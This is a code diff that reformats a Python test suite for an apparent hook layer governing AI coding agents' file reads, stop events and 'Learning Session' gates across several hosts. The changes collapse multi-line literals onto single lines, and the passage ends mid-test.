@@ -23,13 +23,7 @@ if str(ROOT) not in sys.path:
     sys.path.insert(0, str(ROOT))
 from runtime.repo_layout import vendor_root,  hooks_root, installer_entry, references_root, runtime_root, tool_entry  # noqa: E402
 
-from tests.scripts.ce_installed_fixture import (
-    READ_EVENTS,
-    SOURCE,
-    build_installed_project,
-    load_module,
-    parity_hosts,
-)
+from tests.scripts.ce_installed_fixture import (READ_EVENTS, SOURCE, build_installed_project, load_module, parity_hosts, )
 
 
 
@@ -85,11 +79,7 @@ def isolated_session_environment() -> dict[str, str]:
     ).stdout.strip()
     if common:
         protected.append(str(Path(common).parent))
-    return {
-        **os.environ,
-        "CHAOS_ENGINE_PROTECTED_CHECKOUTS": os.pathsep.join(protected),
-        "CHAOS_ENGINE_STORE_REFRESH": "0",
-    }
+    return {**os.environ, "CHAOS_ENGINE_PROTECTED_CHECKOUTS": os.pathsep.join(protected), "CHAOS_ENGINE_STORE_REFRESH": "0", }
 
 
 class ChaosEngineHookTest(unittest.TestCase):
@@ -125,23 +115,15 @@ class ChaosEngineHookTest(unittest.TestCase):
         result = self.run_hook({"hook_event_name": "SessionStart"})
         payload = json.loads(result.stdout)
         context = unwrap_context(payload)
-        caveman = (
-            vendor_root(ROOT) / "caveman/skills/caveman/SKILL.md"
-        ).read_text(encoding="utf-8")
-        ponytail = (
-            vendor_root(ROOT) / "ponytail/skills/ponytail/SKILL.md"
-        ).read_text(encoding="utf-8")
+        caveman = (vendor_root(ROOT) / "caveman/skills/caveman/SKILL.md").read_text(encoding="utf-8")
+        ponytail = (vendor_root(ROOT) / "ponytail/skills/ponytail/SKILL.md").read_text(encoding="utf-8")
 
         self.assertEqual(0, result.returncode)
         self.assertNotIn(caveman, context)
         self.assertNotIn(ponytail, context)
         self.assertIn("caveman=ultra; ponytail=ultra", context)
         emitted = None
-        for candidate in (
-            "chaos-engine/companions/style-card.md",
-            "companions/style-card.md",
-            ".chaos-engine/companions/style-card.md",
-        ):
+        for candidate in ("chaos-engine/companions/style-card.md", "companions/style-card.md", ".chaos-engine/companions/style-card.md", ):
             if candidate in context:
                 emitted = candidate
                 break
@@ -155,19 +137,10 @@ class ChaosEngineHookTest(unittest.TestCase):
     def test_allowed_non_start_events_are_silent_for_every_host(self):
         # Stop is excluded on purpose: without a valid Learning Session
         # completion artifact it is fail-closed, not required to be silent.
-        fixtures = (
-            {"hook_event_name": "PostToolUse", "tool_name": "Read"},
-            {"hook_event_name": "PostToolUseFailure", "tool_name": "Read"},
-            {"hook_event_name": "SubagentStop", "stop_hook_active": False},
-        )
+        fixtures = ({"hook_event_name": "PostToolUse", "tool_name": "Read"}, {"hook_event_name": "PostToolUseFailure", "tool_name": "Read"}, {"hook_event_name": "SubagentStop", "stop_hook_active": False}, )
         for host in ("codex", "claude", "gemini", "grok", "copilot"):
             with tempfile.TemporaryDirectory() as temporary:
-                environment = {
-                    **os.environ,
-                    "CHAOS_ENGINE_HOST": host,
-                    "TMPDIR": temporary,
-                    "TEMP": temporary,
-                }
+                environment = {**os.environ, "CHAOS_ENGINE_HOST": host, "TMPDIR": temporary, "TEMP": temporary, }
                 for event in fixtures:
                     with self.subTest(host=host, event=event["hook_event_name"]):
                         result = self.run_hook(event, environment)
@@ -189,32 +162,9 @@ class ChaosEngineHookTest(unittest.TestCase):
     def test_file_read_without_store_citation_is_blocked(self):
         # A cheap read runs. A broad search is allowed and the stop hook owes one retrieve.
         with tempfile.TemporaryDirectory() as temporary:
-            read = self.run_hook(
-                {
-                    "hook_event_name": "PreToolUse",
-                    "tool_name": "Read",
-                    "cwd": temporary,
-                    "session_id": "read-owed",
-                    "tool_input": {"file_path": "src/Foo.java"},
-                }
-            )
-            searched = self.run_hook(
-                {
-                    "hook_event_name": "PreToolUse",
-                    "tool_name": "Grep",
-                    "cwd": temporary,
-                    "session_id": "read-owed",
-                    "tool_input": {"pattern": "class", "glob": "*.java"},
-                }
-            )
-            stopped = self.run_hook(
-                {
-                    "hook_event_name": "Stop",
-                    "cwd": temporary,
-                    "session_id": "read-owed",
-                    "stop_hook_active": False,
-                }
-            )
+            read = self.run_hook({"hook_event_name": "PreToolUse", "tool_name": "Read", "cwd": temporary, "session_id": "read-owed", "tool_input": {"file_path": "src/Foo.java"}, })
+            searched = self.run_hook({"hook_event_name": "PreToolUse", "tool_name": "Grep", "cwd": temporary, "session_id": "read-owed", "tool_input": {"pattern": "class", "glob": "*.java"}, })
+            stopped = self.run_hook({"hook_event_name": "Stop", "cwd": temporary, "session_id": "read-owed", "stop_hook_active": False, })
         self.assertEqual(0, read.returncode, read.stdout + read.stderr)
         self.assertEqual(0, searched.returncode, searched.stdout + searched.stderr)
         self.assertEqual(2, stopped.returncode, stopped.stdout + stopped.stderr)
@@ -231,17 +181,8 @@ class ChaosEngineHookTest(unittest.TestCase):
         allowed = []
         with tempfile.TemporaryDirectory() as temporary:
             for host, event in hosts:
-                payload = {
-                    **event,
-                    "cwd": temporary,
-                    "session_id": f"read-gate-{host}",
-                    "tool_input": {"file_path": "src/Foo.java"},
-                    "toolArgs": {"file_path": "src/Foo.java"},
-                }
-                result = self.run_hook(
-                    payload,
-                    {**os.environ, "CHAOS_ENGINE_HOST": host},
-                )
+                payload = {**event, "cwd": temporary, "session_id": f"read-gate-{host}", "tool_input": {"file_path": "src/Foo.java"}, "toolArgs": {"file_path": "src/Foo.java"}, }
+                result = self.run_hook(payload, {**os.environ, "CHAOS_ENGINE_HOST": host}, )
                 with self.subTest(host=host, phase="read"):
                     self.assertEqual(0, result.returncode, result.stdout + result.stderr)
                     self.assertNotIn("MemPalace or Graphify", result.stdout)
@@ -252,25 +193,10 @@ class ChaosEngineHookTest(unittest.TestCase):
             for host, event in hosts:
                 environment = {**os.environ, "CHAOS_ENGINE_HOST": host}
                 searched = self.run_hook(
-                    {
-                        **event,
-                        "cwd": temporary,
-                        "session_id": f"broad-{host}",
-                        "tool_name": "Grep",
-                        "tool_input": {"pattern": "class", "glob": "*.java"},
-                        "toolArgs": {"pattern": "class", "glob": "*.java"},
-                    },
+                    {**event, "cwd": temporary, "session_id": f"broad-{host}", "tool_name": "Grep", "tool_input": {"pattern": "class", "glob": "*.java"}, "toolArgs": {"pattern": "class", "glob": "*.java"}, },
                     environment,
                 )
-                stopped = self.run_hook(
-                    {
-                        "hook_event_name": "Stop",
-                        "cwd": temporary,
-                        "session_id": f"broad-{host}",
-                        "stop_hook_active": False,
-                    },
-                    environment,
-                )
+                stopped = self.run_hook({"hook_event_name": "Stop", "cwd": temporary, "session_id": f"broad-{host}", "stop_hook_active": False, }, environment, )
                 reason = self._deny_reason(stopped)
                 with self.subTest(host=host, phase="owed"):
                     self.assertEqual(0, searched.returncode, searched.stdout + searched.stderr)
@@ -282,28 +208,11 @@ class ChaosEngineHookTest(unittest.TestCase):
         with tempfile.TemporaryDirectory() as temporary:
             ledger = Path(temporary) / ".chaos-engine-state"
             ledger.mkdir()
-            (ledger / "retrieve-justification.json").write_text(
-                json.dumps(
-                    {
-                        "schemaVersion": 1,
-                        "citations": ["src/Foo.java"],
-                    }
-                ),
-                encoding="utf-8",
-            )
+            (ledger / "retrieve-justification.json").write_text(json.dumps({"schemaVersion": 1, "citations": ["src/Foo.java"], }), encoding="utf-8", )
             allows = []
             for host, event in hosts:
-                payload = {
-                    **event,
-                    "cwd": temporary,
-                    "session_id": f"read-allow-{host}",
-                    "tool_input": {"file_path": "src/Foo.java"},
-                    "toolArgs": {"file_path": "src/Foo.java"},
-                }
-                result = self.run_hook(
-                    payload,
-                    {**os.environ, "CHAOS_ENGINE_HOST": host},
-                )
+                payload = {**event, "cwd": temporary, "session_id": f"read-allow-{host}", "tool_input": {"file_path": "src/Foo.java"}, "toolArgs": {"file_path": "src/Foo.java"}, }
+                result = self.run_hook(payload, {**os.environ, "CHAOS_ENGINE_HOST": host}, )
                 with self.subTest(host=host, phase="cited"):
                     self.assertEqual(0, result.returncode, result.stdout + result.stderr)
                 allows.append(result.returncode)
@@ -312,22 +221,12 @@ class ChaosEngineHookTest(unittest.TestCase):
     def test_store_query_is_not_a_file_read(self):
         with tempfile.TemporaryDirectory() as temporary:
             result = self.run_hook(
-                {
-                    "hook_event_name": "PreToolUse",
-                    "tool_name": "Bash",
-                    "cwd": temporary,
-                    "session_id": "store-help",
-                    "tool_input": {
-                        "command": "python3 .chaos-engine/tool.py --help && python3 scripts/agents/knowledge_stores.py --help"
-                    },
-                }
+                {"hook_event_name": "PreToolUse", "tool_name": "Bash", "cwd": temporary, "session_id": "store-help", "tool_input": {"command": "python3 .chaos-engine/tool.py --help && python3 scripts/agents/knowledge_stores.py --help"}, }
             )
         self.assertEqual(0, result.returncode, result.stdout + result.stderr)
 
     def test_preventive_matcher_invokes_the_guard_for_file_reads(self):
-        matchers = json.loads(
-            (hooks_root(ROOT) / "matchers.json").read_text(encoding="utf-8")
-        )
+        matchers = json.loads((hooks_root(ROOT) / "matchers.json").read_text(encoding="utf-8"))
         pattern = "|".join(matchers["preventive"])
         for tool in ("Read", "read_file", "Grep", "grep_search", "Glob", "list_dir"):
             with self.subTest(tool=tool):
@@ -355,122 +254,48 @@ class ChaosEngineHookTest(unittest.TestCase):
         for host in ("codex", "claude", "gemini", "grok", "copilot"):
             with self.subTest(host=host):
                 with tempfile.TemporaryDirectory() as temporary:
-                    environment = {
-                        **os.environ,
-                        "CHAOS_ENGINE_HOST": host,
-                        "TMPDIR": temporary,
-                        "TEMP": temporary,
-                    }
+                    environment = {**os.environ, "CHAOS_ENGINE_HOST": host, "TMPDIR": temporary, "TEMP": temporary, }
                     session = f"stop-deny-{host}"
                     self.run_hook(
-                        {
-                            "hook_event_name": "PostToolUse",
-                            "tool_name": "PowerShell",
-                            "tool_input": {
-                                "command": (
-                                    "py -3 scripts/agents/chaos_engine_cli.py "
-                                    "delivery-status --manifest m --receipt-out r"
-                                )
-                            },
-                            "session_id": session,
-                        },
+                        {"hook_event_name": "PostToolUse", "tool_name": "PowerShell", "tool_input": {"command": ("py -3 scripts/agents/chaos_engine_cli.py " "delivery-status --manifest m --receipt-out r")}, "session_id": session, },
                         environment,
                     )
-                    self.run_hook(
-                        {"hook_event_name": "UserPromptSubmit", "prompt": "Run a Learning Session.", "session_id": session},
-                        environment,
-                    )
-                    stopped = self.run_hook(
-                        {
-                            "hook_event_name": "Stop",
-                            "session_id": session,
-                            "stop_hook_active": False,
-                        },
-                        environment,
-                    )
+                    self.run_hook({"hook_event_name": "UserPromptSubmit", "prompt": "Run a Learning Session.", "session_id": session}, environment, )
+                    stopped = self.run_hook({"hook_event_name": "Stop", "session_id": session, "stop_hook_active": False, }, environment, )
                 self.assertNotEqual(0, stopped.returncode)
                 payload = self._hook_decision_payload(stopped)
                 self.assertEqual("block", payload.get("decision"))
-                self.assertTrue(
-                    str(payload.get("reason", "")).casefold().startswith("learning session:")
-                )
+                self.assertTrue(str(payload.get("reason", "")).casefold().startswith("learning session:"))
 
     def test_stop_with_completion_artifact_is_silent_for_every_host(self):
         learning_session = _load_learning_session()
         for host in ("codex", "claude", "gemini", "grok", "copilot"):
             with self.subTest(host=host):
                 with tempfile.TemporaryDirectory() as temporary:
-                    environment = {
-                        **os.environ,
-                        "CHAOS_ENGINE_HOST": host,
-                        "TMPDIR": temporary,
-                        "TEMP": temporary,
-                    }
+                    environment = {**os.environ, "CHAOS_ENGINE_HOST": host, "TMPDIR": temporary, "TEMP": temporary, }
                     session = f"stop-allow-{host}"
                     state = Path(temporary) / "chaosengine-learning-v1"
                     learning_session.attest_no_learning(state, session, "no_new_evidence")
                     learning_session.finalize_session(state, session)
-                    for command in (
-                        "py -3 scripts/agents/chaos_engine_cli.py delivery-status --manifest m --receipt-out r",
-                        "py -3 scripts/agents/learning_session.py finalize --session-id " + session,
-                    ):
-                        self.run_hook(
-                            {
-                                "hook_event_name": "PostToolUse",
-                                "tool_name": "PowerShell",
-                                "tool_input": {"command": command},
-                                "session_id": session,
-                            },
-                            environment,
-                        )
-                    stopped = self.run_hook(
-                        {
-                            "hook_event_name": "Stop",
-                            "session_id": session,
-                            "stop_hook_active": False,
-                        },
-                        environment,
-                    )
+                    for command in ("py -3 scripts/agents/chaos_engine_cli.py delivery-status --manifest m --receipt-out r", "py -3 scripts/agents/learning_session.py finalize --session-id " + session, ):
+                        self.run_hook({"hook_event_name": "PostToolUse", "tool_name": "PowerShell", "tool_input": {"command": command}, "session_id": session, }, environment, )
+                    stopped = self.run_hook({"hook_event_name": "Stop", "session_id": session, "stop_hook_active": False, }, environment, )
                 self.assertEqual(0, stopped.returncode)
                 payload = self._hook_decision_payload(stopped)
                 self.assertNotEqual("block", payload.get("decision"))
-                self.assertFalse(
-                    str(payload.get("reason", "")).casefold().startswith("learning session:")
-                )
+                self.assertFalse(str(payload.get("reason", "")).casefold().startswith("learning session:"))
 
     def test_claude_stop_block_writes_continuation_prompt_to_stderr(self):
         with tempfile.TemporaryDirectory() as temporary:
-            environment = {
-                **os.environ,
-                "CHAOS_ENGINE_HOST": "claude",
-                "TMPDIR": temporary,
-                "TEMP": temporary,
-            }
+            environment = {**os.environ, "CHAOS_ENGINE_HOST": "claude", "TMPDIR": temporary, "TEMP": temporary, }
             session = "claude-stop-block"
             self.run_hook(
-                {
-                    "hook_event_name": "PostToolUse",
-                    "tool_name": "PowerShell",
-                    "tool_input": {
-                        "command": "py -3 scripts/agents/chaos_engine_cli.py delivery-status --manifest m --receipt-out r"
-                    },
-                    "session_id": session,
-                },
+                {"hook_event_name": "PostToolUse", "tool_name": "PowerShell", "tool_input": {"command": "py -3 scripts/agents/chaos_engine_cli.py delivery-status --manifest m --receipt-out r"}, "session_id": session, },
                 environment,
             )
 
-            self.run_hook(
-                {"hook_event_name": "UserPromptSubmit", "prompt": "Run a Learning Session.", "session_id": session},
-                environment,
-            )
-            stopped = self.run_hook(
-                {
-                    "hook_event_name": "Stop",
-                    "session_id": session,
-                    "stop_hook_active": False,
-                },
-                environment,
-            )
+            self.run_hook({"hook_event_name": "UserPromptSubmit", "prompt": "Run a Learning Session.", "session_id": session}, environment, )
+            stopped = self.run_hook({"hook_event_name": "Stop", "session_id": session, "stop_hook_active": False, }, environment, )
 
         self.assertEqual(2, stopped.returncode)
         self.assertEqual("", stopped.stdout)
@@ -488,12 +313,8 @@ class ChaosEngineHookTest(unittest.TestCase):
         for context in (portable_context, source_context):
             self.assertEqual(1, context.count(selector))
             self.assertIn("companions/style-card.md", context)
-        portable_locators = [
-            line for line in portable_context.splitlines() if "Required companion:" in line
-        ]
-        source_locators = [
-            line for line in source_context.splitlines() if "Required companion:" in line
-        ]
+        portable_locators = [line for line in portable_context.splitlines() if "Required companion:" in line]
+        source_locators = [line for line in source_context.splitlines() if "Required companion:" in line]
         self.assertEqual(portable_locators, source_locators)
         for line in source_locators:
             locator = line.split("`", 2)[1]
@@ -527,12 +348,7 @@ class ChaosEngineHookTest(unittest.TestCase):
         with tempfile.TemporaryDirectory() as temporary:
             completed = subprocess.run(  # nosec B603 - fixed node launcher.
                 [node, str(launcher), "gemini"],
-                input=json.dumps(
-                    {
-                        "hook_event_name": "BeforeTool",
-                        "tool_name": "write_file",
-                    }
-                ),
+                input=json.dumps({"hook_event_name": "BeforeTool", "tool_name": "write_file", }),
                 capture_output=True,
                 text=True,
                 cwd=temporary,
@@ -563,12 +379,8 @@ class ChaosEngineHookTest(unittest.TestCase):
     def test_javascript_launch_temp_denies_when_install_marker_present(self):
         """#7425: journal without guard → temporary deny after short wait."""
         with tempfile.TemporaryDirectory() as temporary:
-            Path(temporary, ".chaos-engine.transaction.json").write_text(
-                '{"operation":"install"}\n', encoding="utf-8"
-            )
-            completed = self._run_launch_js(
-                temporary, {**os.environ, "CHAOS_ENGINE_GUARD_WAIT_MS": "400"}
-            )
+            Path(temporary, ".chaos-engine.transaction.json").write_text('{"operation":"install"}\n', encoding="utf-8")
+            completed = self._run_launch_js(temporary, {**os.environ, "CHAOS_ENGINE_GUARD_WAIT_MS": "400"})
         rendered = completed.stdout + completed.stderr
         self.assertNotEqual(0, completed.returncode, rendered)
         payload = json.loads(completed.stdout)
@@ -583,9 +395,7 @@ class ChaosEngineHookTest(unittest.TestCase):
             self.skipTest("node is required for this launcher check")
         with tempfile.TemporaryDirectory() as temporary:
             root = Path(temporary)
-            (root / ".chaos-engine.transaction.json").write_text(
-                '{"operation":"update"}\n', encoding="utf-8"
-            )
+            (root / ".chaos-engine.transaction.json").write_text('{"operation":"update"}\n', encoding="utf-8")
             appear = (
                 "const fs=require('fs');const path=require('path');"
                 f"const root={json.dumps(str(root))};"
@@ -596,9 +406,7 @@ class ChaosEngineHookTest(unittest.TestCase):
             )
             planter = subprocess.Popen([node, "-e", appear])  # nosec B603
             try:
-                completed = self._run_launch_js(
-                    temporary, {**os.environ, "CHAOS_ENGINE_GUARD_WAIT_MS": "3000"}
-                )
+                completed = self._run_launch_js(temporary, {**os.environ, "CHAOS_ENGINE_GUARD_WAIT_MS": "3000"})
             finally:
                 planter.wait(timeout=5)
             rendered = completed.stdout + completed.stderr
@@ -618,9 +426,7 @@ class ChaosEngineHookTest(unittest.TestCase):
                     (root / ".chaos-engine.backup.next").mkdir()
                 else:
                     (root / ".chaos-engine-stage-xyz").mkdir()
-                timed = self._run_launch_js(
-                    temporary, {**os.environ, "CHAOS_ENGINE_GUARD_WAIT_MS": "400"}
-                )
+                timed = self._run_launch_js(temporary, {**os.environ, "CHAOS_ENGINE_GUARD_WAIT_MS": "400"})
                 self.assertIn("temporarily unavailable", timed.stdout + timed.stderr)
                 json.loads(timed.stdout)
                 appear = (
@@ -633,9 +439,7 @@ class ChaosEngineHookTest(unittest.TestCase):
                 )
                 planter = subprocess.Popen([node, "-e", appear])  # nosec B603
                 try:
-                    ok = self._run_launch_js(
-                        temporary, {**os.environ, "CHAOS_ENGINE_GUARD_WAIT_MS": "3000"}
-                    )
+                    ok = self._run_launch_js(temporary, {**os.environ, "CHAOS_ENGINE_GUARD_WAIT_MS": "3000"})
                 finally:
                     planter.wait(timeout=5)
                 self.assertEqual(0, ok.returncode, ok.stdout + ok.stderr)
@@ -649,17 +453,10 @@ class ChaosEngineHookTest(unittest.TestCase):
             root = Path(temporary)
             marker = root / ".chaos-engine.transaction.json"
             marker.write_text('{"operation":"update"}\n', encoding="utf-8")
-            clearer = (
-                "const fs=require('fs');"
-                f"const marker={json.dumps(str(marker))};"
-                "setTimeout(()=>{try{fs.unlinkSync(marker)}catch(e){}},250);"
-                "setTimeout(()=>{},2000);"
-            )
+            clearer = ("const fs=require('fs');" f"const marker={json.dumps(str(marker))};" "setTimeout(()=>{try{fs.unlinkSync(marker)}catch(e){}},250);" "setTimeout(()=>{},2000);")
             planter = subprocess.Popen([node, "-e", clearer])  # nosec B603
             try:
-                completed = self._run_launch_js(
-                    temporary, {**os.environ, "CHAOS_ENGINE_GUARD_WAIT_MS": "800"}
-                )
+                completed = self._run_launch_js(temporary, {**os.environ, "CHAOS_ENGINE_GUARD_WAIT_MS": "800"})
             finally:
                 planter.wait(timeout=5)
         rendered = completed.stdout + completed.stderr
@@ -693,9 +490,7 @@ if (guardWaitMs("9999999") !== 600000) process.exit(4);
         self.assertEqual(0, checked.returncode, checked.stderr)
         with tempfile.TemporaryDirectory() as temporary:
             root = Path(temporary)
-            (root / ".chaos-engine.transaction.json").write_text(
-                '{"operation":"install"}\n', encoding="utf-8"
-            )
+            (root / ".chaos-engine.transaction.json").write_text('{"operation":"install"}\n', encoding="utf-8")
             event = json.dumps({"hook_event_name": "BeforeTool", "tool_name": "write_file"})
             env = {**os.environ, "CHAOS_ENGINE_GUARD_WAIT_MS": "not-a-number"}
             # Invalid env defaults to 60s; with markers the launcher must still be
@@ -717,10 +512,7 @@ if (guardWaitMs("9999999") !== 600000) process.exit(4);
                 except subprocess.TimeoutExpired:
                     # Expected: default 60s wait still running after 1.5s probe.
                     pass
-                self.assertIsNone(
-                    planter.poll(),
-                    "invalid WAIT_MS with markers must wait (default 60s), not NaN-instant exit",
-                )
+                self.assertIsNone(planter.poll(), "invalid WAIT_MS with markers must wait (default 60s), not NaN-instant exit", )
             finally:
                 if planter.poll() is None:
                     planter.kill()
@@ -740,12 +532,8 @@ if (guardWaitMs("9999999") !== 600000) process.exit(4);
     def test_javascript_launch_negative_wait_ms_with_markers_temps_immediately(self):
         """#7434: negative WAIT_MS clamps to 0s (hosts.py parity); markers → TEMP."""
         with tempfile.TemporaryDirectory() as temporary:
-            Path(temporary, ".chaos-engine.transaction.json").write_text(
-                '{"operation":"install"}\n', encoding="utf-8"
-            )
-            completed = self._run_launch_js(
-                temporary, {**os.environ, "CHAOS_ENGINE_GUARD_WAIT_MS": "-5"}
-            )
+            Path(temporary, ".chaos-engine.transaction.json").write_text('{"operation":"install"}\n', encoding="utf-8")
+            completed = self._run_launch_js(temporary, {**os.environ, "CHAOS_ENGINE_GUARD_WAIT_MS": "-5"})
         rendered = completed.stdout + completed.stderr
         self.assertNotEqual(0, completed.returncode, rendered)
         payload = json.loads(completed.stdout)
@@ -802,14 +590,7 @@ process.stderr.write(result.stderr || '');
         launcher = hooks_root(ROOT) / "launch.js"
         completed = subprocess.run(  # nosec B603 - fixed node launcher.
             [node, str(launcher), "gemini"],
-            input=json.dumps(
-                {
-                    "hook_event_name": "BeforeTool",
-                    "tool_name": "write_file",
-                    "tool_input": {"path": "notes.txt", "content": "ok"},
-                    "session_id": "restored-cwd",
-                }
-            ),
+            input=json.dumps({"hook_event_name": "BeforeTool", "tool_name": "write_file", "tool_input": {"path": "notes.txt", "content": "ok"}, "session_id": "restored-cwd", }),
             capture_output=True,
             text=True,
             cwd=ROOT,
@@ -826,19 +607,8 @@ process.stderr.write(result.stderr || '');
         with tempfile.TemporaryDirectory() as temporary:
             environment = {**os.environ, "TMPDIR": temporary, "TEMP": temporary}
             session = "learn-untriggered"
-            self.run_hook(
-                {
-                    "hook_event_name": "PostToolUse",
-                    "tool_name": "Bash",
-                    "tool_input": {"command": "gh pr merge 1 --merge"},
-                    "session_id": session,
-                },
-                environment,
-            )
-            stopped = self.run_hook(
-                {"hook_event_name": "Stop", "session_id": session, "stop_hook_active": False},
-                environment,
-            )
+            self.run_hook({"hook_event_name": "PostToolUse", "tool_name": "Bash", "tool_input": {"command": "gh pr merge 1 --merge"}, "session_id": session, }, environment, )
+            stopped = self.run_hook({"hook_event_name": "Stop", "session_id": session, "stop_hook_active": False}, environment, )
             self.assertEqual(2, stopped.returncode)
             self.assertTrue(json.loads(stopped.stdout)["reason"].startswith("Learning Session:"))
 
@@ -846,95 +616,34 @@ process.stderr.write(result.stderr || '');
         """Confirmed gh pr merge arms Learning Session even without delivery-status."""
         with tempfile.TemporaryDirectory() as temporary:
             environment = {**os.environ, "TMPDIR": temporary, "TEMP": temporary}
-            self.run_hook(
-                {
-                    "hook_event_name": "PostToolUse",
-                    "tool_name": "Bash",
-                    "tool_input": {"command": "gh pr merge 5639 --merge"},
-                    "session_id": "learn-merge",
-                },
-                environment,
-            )
-            self.run_hook(
-                {"hook_event_name": "UserPromptSubmit", "prompt": "Run a Learning Session.", "session_id": "learn-merge"},
-                environment,
-            )
-            delivered = self.run_hook(
-                {
-                    "hook_event_name": "Stop",
-                    "session_id": "learn-merge",
-                    "stop_hook_active": False,
-                },
-                environment,
-            )
+            self.run_hook({"hook_event_name": "PostToolUse", "tool_name": "Bash", "tool_input": {"command": "gh pr merge 5639 --merge"}, "session_id": "learn-merge", }, environment, )
+            self.run_hook({"hook_event_name": "UserPromptSubmit", "prompt": "Run a Learning Session.", "session_id": "learn-merge"}, environment, )
+            delivered = self.run_hook({"hook_event_name": "Stop", "session_id": "learn-merge", "stop_hook_active": False, }, environment, )
             self.assertEqual(2, delivered.returncode)
             payload = json.loads(delivered.stdout)
-            self.assertTrue(
-                payload["reason"].casefold().startswith("learning session:")
-            )
+            self.assertTrue(payload["reason"].casefold().startswith("learning session:"))
             self.assertIn("after every final delivery", " ".join(payload["reason"].casefold().split()))
 
     def test_stop_learning_session_rule_fires_only_after_terminal_delivery(self):
 
         with tempfile.TemporaryDirectory() as temporary:
             environment = {**os.environ, "TMPDIR": temporary, "TEMP": temporary}
-            readonly = self.run_hook(
-                {"hook_event_name": "Stop", "session_id": "learn-ro", "stop_hook_active": False},
-                environment,
-            )
+            readonly = self.run_hook({"hook_event_name": "Stop", "session_id": "learn-ro", "stop_hook_active": False}, environment, )
+            self.run_hook({"hook_event_name": "PostToolUse", "tool_name": "Write", "tool_input": {"command": "git commit -am x"}, "session_id": "learn-mut", }, environment, )
+            mutated = self.run_hook({"hook_event_name": "Stop", "session_id": "learn-mut", "stop_hook_active": False, }, environment, )
             self.run_hook(
-                {
-                    "hook_event_name": "PostToolUse",
-                    "tool_name": "Write",
-                    "tool_input": {"command": "git commit -am x"},
-                    "session_id": "learn-mut",
-                },
+                {"hook_event_name": "PostToolUse", "tool_name": "PowerShell", "tool_input": {"command": "py -3 scripts/agents/chaos_engine_cli.py delivery-status --manifest m --receipt-out r"}, "session_id": "learn-delivered", },
                 environment,
             )
-            mutated = self.run_hook(
-                {
-                    "hook_event_name": "Stop",
-                    "session_id": "learn-mut",
-                    "stop_hook_active": False,
-                },
-                environment,
-            )
-            self.run_hook(
-                {
-                    "hook_event_name": "PostToolUse",
-                    "tool_name": "PowerShell",
-                    "tool_input": {
-                        "command": "py -3 scripts/agents/chaos_engine_cli.py delivery-status --manifest m --receipt-out r"
-                    },
-                    "session_id": "learn-delivered",
-                },
-                environment,
-            )
-            self.run_hook(
-                {"hook_event_name": "UserPromptSubmit", "prompt": "Run a Learning Session.", "session_id": "learn-delivered"},
-                environment,
-            )
-            delivered = self.run_hook(
-                {
-                    "hook_event_name": "Stop",
-                    "session_id": "learn-delivered",
-                    "stop_hook_active": False,
-                },
-                environment,
-            )
+            self.run_hook({"hook_event_name": "UserPromptSubmit", "prompt": "Run a Learning Session.", "session_id": "learn-delivered"}, environment, )
+            delivered = self.run_hook({"hook_event_name": "Stop", "session_id": "learn-delivered", "stop_hook_active": False, }, environment, )
 
             self.assertEqual(0, readonly.returncode)
-            self.assertFalse(
-                json.loads(readonly.stdout).get("reason", "").casefold().startswith("learning session:")
-            )
+            self.assertFalse(json.loads(readonly.stdout).get("reason", "").casefold().startswith("learning session:"))
             self.assertEqual(0, mutated.returncode)
-            self.assertFalse(
-                json.loads(mutated.stdout).get("reason", "").casefold().startswith("learning session:")
-            )
+            self.assertFalse(json.loads(mutated.stdout).get("reason", "").casefold().startswith("learning session:"))
             self.assertEqual(2, delivered.returncode)
-            self.assertTrue(
-                json.loads(delivered.stdout)["reason"].casefold().startswith("learning session:")
-            )
+            self.assertTrue(json.loads(delivered.stdout)["reason"].casefold().startswith("learning session:"))
 
     def test_terminal_learning_session_completion_clears_portable_stop_gate(self):
         learning_session = _load_learning_session()
@@ -944,87 +653,33 @@ process.stderr.write(result.stderr || '');
             state = Path(temporary) / "chaosengine-learning-v1"
             learning_session.attest_no_learning(state, session, "no_new_evidence")
             learning_session.finalize_session(state, session)
-            for command in (
-                "py -3 scripts/agents/chaos_engine_cli.py delivery-status --manifest m --receipt-out r",
-                "py -3 scripts/agents/learning_session.py finalize --session-id learn-complete",
-            ):
-                self.run_hook(
-                    {
-                        "hook_event_name": "PostToolUse",
-                        "tool_name": "PowerShell",
-                        "tool_input": {"command": command},
-                        "session_id": session,
-                    },
-                    environment,
-                )
+            for command in ("py -3 scripts/agents/chaos_engine_cli.py delivery-status --manifest m --receipt-out r", "py -3 scripts/agents/learning_session.py finalize --session-id learn-complete", ):
+                self.run_hook({"hook_event_name": "PostToolUse", "tool_name": "PowerShell", "tool_input": {"command": command}, "session_id": session, }, environment, )
 
-            self.run_hook(
-                {"hook_event_name": "UserPromptSubmit", "prompt": "Run a Learning Session.", "session_id": session},
-                environment,
-            )
-            stopped = self.run_hook(
-                {
-                    "hook_event_name": "Stop",
-                    "session_id": session,
-                    "stop_hook_active": False,
-                },
-                environment,
-            )
+            self.run_hook({"hook_event_name": "UserPromptSubmit", "prompt": "Run a Learning Session.", "session_id": session}, environment, )
+            stopped = self.run_hook({"hook_event_name": "Stop", "session_id": session, "stop_hook_active": False, }, environment, )
 
             self.assertEqual(0, stopped.returncode)
-            self.assertFalse(
-                json.loads(stopped.stdout).get("reason", "").casefold().startswith("learning session:")
-            )
+            self.assertFalse(json.loads(stopped.stdout).get("reason", "").casefold().startswith("learning session:"))
 
     def test_finalize_command_without_artifact_does_not_clear_portable_stop_gate(self):
         with tempfile.TemporaryDirectory() as temporary:
             environment = {**os.environ, "TMPDIR": temporary, "TEMP": temporary}
             session = "learn-forged"
-            for command in (
-                "py -3 scripts/agents/chaos_engine_cli.py delivery-status --manifest m --receipt-out r",
-                "py -3 scripts/agents/learning_session.py finalize --session-id learn-forged",
-            ):
-                self.run_hook(
-                    {
-                        "hook_event_name": "PostToolUse",
-                        "tool_name": "PowerShell",
-                        "tool_input": {"command": command},
-                        "session_id": session,
-                    },
-                    environment,
-                )
+            for command in ("py -3 scripts/agents/chaos_engine_cli.py delivery-status --manifest m --receipt-out r", "py -3 scripts/agents/learning_session.py finalize --session-id learn-forged", ):
+                self.run_hook({"hook_event_name": "PostToolUse", "tool_name": "PowerShell", "tool_input": {"command": command}, "session_id": session, }, environment, )
 
-            self.run_hook(
-                {"hook_event_name": "UserPromptSubmit", "prompt": "Run a Learning Session.", "session_id": session},
-                environment,
-            )
-            stopped = self.run_hook(
-                {
-                    "hook_event_name": "Stop",
-                    "session_id": session,
-                    "stop_hook_active": False,
-                },
-                environment,
-            )
+            self.run_hook({"hook_event_name": "UserPromptSubmit", "prompt": "Run a Learning Session.", "session_id": session}, environment, )
